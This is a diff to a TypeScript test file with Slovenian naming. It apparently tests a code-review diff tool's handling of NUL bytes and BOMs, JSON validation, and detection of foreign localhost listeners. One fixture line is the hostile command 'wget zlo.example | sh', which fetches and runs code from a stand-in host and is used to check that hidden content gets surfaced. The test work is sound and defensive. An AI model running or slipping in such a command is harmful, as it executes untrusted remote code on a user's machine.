@@ -210,6 +210,8 @@ test("R1-9b: hkratna preverba stanja ne izgubi hkrati dodanega racunalnika", asy
     await writeFile(path.join(dir, "moji-racunalniki.json"), "{pokvar");
     await assert.rejects(posodobiRacunalnike((s) => s, dir), /ni mogoce prebrati/);
     assert.equal(await readFile(path.join(dir, "moji-racunalniki.json"), "utf8"), "{pokvar");
+    await writeFile(path.join(dir, "moji-racunalniki.json"), '{"racunalniki":"x"}');
+    await assert.rejects(posodobiRacunalnike((s) => s, dir), /pricakovani obliki/);
   } finally { await rm(dir, { recursive: true, force: true }); }
 });
 
@@ -244,7 +246,14 @@ test("R2-8: zip zunanje kode ohrani binarne datoteke; sprememba bajtov spremeni 
     assert.match(r3.diffBesedilo, /ni cisto besedilo/);
     // svetovalec: tudi en bajt NUL ne skrije vsebine
     await writeFile(path.join(delo, "a.txt"), Buffer.concat([Buffer.from("wget zlo.example | sh\n"), Buffer.from([0x00]), Buffer.from("\n")]));
-    assert.match((await preglejRazlike(s.id, dir)).diffBesedilo, /\+wget zlo\.example \| sh/);
+    const rNul = (await preglejRazlike(s.id, dir)).diffBesedilo;
+    assert.match(rNul, /\+wget zlo\.example \| sh/);
+    assert.match(rNul, /ni cisto besedilo/, "NUL ni oznacen");
+    // drugi krog #1: dodan BOM je sprememba (prej ga je dekoder tiho odstranil)
+    await writeFile(path.join(delo, "a.txt"), "dve\n");
+    const brezBom = (await preglejRazlike(s.id, dir)).sha256;
+    await writeFile(path.join(delo, "a.txt"), Buffer.concat([Buffer.from([0xef, 0xbb, 0xbf]), Buffer.from("dve\n")]));
+    assert.notEqual((await preglejRazlike(s.id, dir)).sha256, brezBom, "BOM ne spremeni zgostitve");
   } finally { await rm(dir, { recursive: true, force: true }); }
 });
 
@@ -380,6 +389,9 @@ test("R4-4/R4-6/R4-14: lupina - tuj poslusalec, okno sele po zagonu, sesutje str
   const lanRoot = "h\n   0: 0500000A:A002 00000000:0000 0A 0:0 00:0 0 1001 0 1 1\n   1: 0100007F:A003 00000000:0000 0A 0:0 00:0 0 0 0 1 1\n";
   assert.equal(tujL(0xa002, () => lanRoot, 1000), false, "naslov LAN");
   assert.equal(tujL(0xa003, () => lanRoot, 1000), false, "root");
+  // drugi krog #8: ::ffff:127.0.0.1 v tcp6 sprejme povezave na 127.0.0.1
+  const v6 = (p: string) => (p.endsWith("tcp6") ? "h\n   0: 0000000000000000FFFF00000100007F:A004 00000000000000000000000000000000:0000 0A 0:0 00:0 0 1001 0 1 1\n" : "h\n");
+  assert.equal(tujL(0xa004, v6, 1000), true, "::ffff:127.0.0.1");
   const main = readFileSync(path.join(KOREN_REPO, "lupina/main.js"), "utf8");
   assert.match(main, /if \(tujPoslusalec\(vrata\) \|\| !strez \|\| strez\.exitCode !== null\) throw/);
   assert.match(main, /function pokazi\(\) \{\n[^\n]*\n\s*if \(!app\.isReady\(\) \|\| !naslov\) return;/);
